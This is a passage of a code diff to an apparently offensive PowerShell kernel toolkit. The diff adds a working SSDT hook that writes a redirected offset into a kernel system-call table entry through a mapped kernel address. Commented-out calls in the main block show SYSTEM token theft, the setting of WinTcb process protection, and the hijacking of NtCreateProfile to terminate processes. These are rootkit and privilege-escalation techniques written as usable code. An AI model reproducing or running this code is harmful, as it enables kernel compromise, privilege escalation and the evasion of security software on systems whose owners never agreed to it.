+        }
+
+        switch ($Resolve) {
+            'Export' {
+                $FuncRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName $FuncName |
+                    Select-Object -ExpandProperty RVA
+                if ($null -eq $FuncRVA -or $FuncRVA -eq 0) {
+                    throw "Export not found: ntoskrnl!$FuncName"
+                }
+            }
+            'Symbol' {
+                $FuncRVA = Resolve-SymbolRva -FunctionName $FuncName
+                if ($null -eq $FuncRVA -or $FuncRVA -eq 0) {
+                    throw "Symbol not found: $FuncName"
+                }
+            }
+            'Auto' {
+                try {
+                    $FuncRVA = Resolve-SymbolRva -FunctionName $FuncName
+                } catch {}
+
+                if ($null -eq $FuncRVA -or $FuncRVA -eq 0) {
+                    try {
+                        $FuncRVA = Resolve-ExportAddress -DllName ntoskrnl.exe -FunctionName $FuncName |
+                            Select-Object -ExpandProperty RVA
+                    } catch {}
+                }
+
+                if ($null -eq $FuncRVA -or $FuncRVA -eq 0) {
+                    throw "Failed to resolve '$FuncName' via Export or Symbol."
+                }
+            }
+        }
+    }
+
+    if ($null -eq $FuncRVA -or ($FuncRVA -eq 0 -and [string]::IsNullOrEmpty($FuncName))) {
+        throw "Failed to resolve RVA (Function='$FuncName', FuncRVA=$FuncRVA)"
+    }
+
+    $ServiceTableRVA = $ServiceBase - $KernelBase
+    $NewOffset       = (($FuncRVA - $ServiceTableRVA) -shl 4) -bor $StackParams
+
+    if ($NewOffset -lt [int32]::MinValue -or $NewOffset -gt [int32]::MaxValue) {
+        throw "Value out of range: Calculated offset ($NewOffset) exceeds 32-bit signed integer limits."
+    }
+
+    $State = (& $GetRecoveryState)
+    if ($State.RecoverFlag) {
+        Write-Warning "EntryValue ($EntryValue) recovered from previous crash"
+        $EntryValue = [Int32]::Parse($State.Value)
+    }
+    & $SetRecoveryState -Value $EntryValue -Status "Pending"
+
+    $MapObj = $null
+    try {
+        $MapObj = Map-KernelAddress -Handle $Handle `
+            -TargetVA $EntryAddress -Kernel
+
+        if ($null -eq $MapObj -or -not $MapObj.MappedSuccessfully) {
+            throw "Map-KernelAddress failed for SSDT entry at 0x$($EntryAddress.ToString('X16'))"
+        }
+
+        [Marshal]::WriteInt32(
+            $MapObj.Pointer, [Int32]$NewOffset
+        )
+    }
+    catch {
+        if ($null -ne $MapObj) {
+            try { UnMap-KernelAddress -BindResult $MapObj } catch { }
+        }
+        & $SetRecoveryState -Status "Failed"
+        throw
+    }
+
+    return [PSCustomObject]@{
+        MapObj       = $MapObj
+        EntryValue   = $EntryValue
+        EntryAddress = $EntryAddress
+        Handle       = $Handle
+        Hook         = $Hook
+        SysCallVal   = $SysCallVal
+        Hooked       = $true
     }
 }
 #endregion
@@ -5941,7 +6754,7 @@ Write-Host
 
 try {
     
-    # Job here  
+    # Job here
 
     # Read Firmware tables
     #Format-FirmwareTables -Handle $hFile
@@ -5954,13 +6767,19 @@ try {
     $ntBase = [Int64]$ntMod.ImageBase
 
     # self-mapped PTE walk
-    Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
+    #Resolve-VaToPa -Handle $hFile -Va $ntBase #-Log
     # SuperFetch Reverse walk
-    Resolve-KernelPhysicalAddress -Handle $hFile -TargetVA $ntBase #-Mode Kernel
+    #Resolve-KernelPhysicalAddress -Handle $hFile -TargetVA $ntBase #-Mode Kernel
     # Cr3 Page Table Walk
-    Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$ntBase) -ProcessID 4 | select -ExpandProperty PhysicalAddress
+    #Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$ntBase) -ProcessID 4 | select -ExpandProperty PhysicalAddress
     # MmGetPhysicalAddress Api
-    Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntBase  | select -ExpandProperty PhysicalAddress
+    #Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntBase  | select -ExpandProperty PhysicalAddress
+
+    #Get-ProcessList -Handle $hFile -Source CsrList | select -ExpandProperty Processes
+    #Get-EprocessInfo -Handle $hFile -ProcessId $PID
+
+    #Set-ProcessToken -Handle $hFile -SourcePid 4 -TargetPid $PID
+    #Set-ProcessProtection -Handle $hFile -ProcessId $PID -Signer WinTcb -Type PP
 
     # Bind Kernel Address to user
     #[Int64]$TargetVA = (Get-NtBuildNumber).VA
@@ -6002,6 +6821,21 @@ try {
     #     $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
     #     Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
     # }
+
+    #$ProcID = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru |
+    #    Select-Object -ExpandProperty Id
+    #$eProc = Get-ProcessEprocess -Handle $hFile -ProcessId $ProcID |
+    #    Select-Object -ExpandProperty EprocessAddress
+    #$ctx = Set-SsdtHook -Handle $hFile `
+    #    -Hook "NtCreateProfile" `
+    #    -FuncName PsTerminateProcess `
+    #    -Resolve Symbol `
+    #    -Index 2
+    #$res = Invoke-UnmanagedMethod -Dll ntdll.dll `
+    #    -Function NtCreateProfile `
+    #    -Values @($eProc, 0L) `
+    #    -Return int64
+    #Set-SsdtHook -Remove -Context $ctx
 }
 finally {
   Release-IntPtr $hFile -Method NtHandle
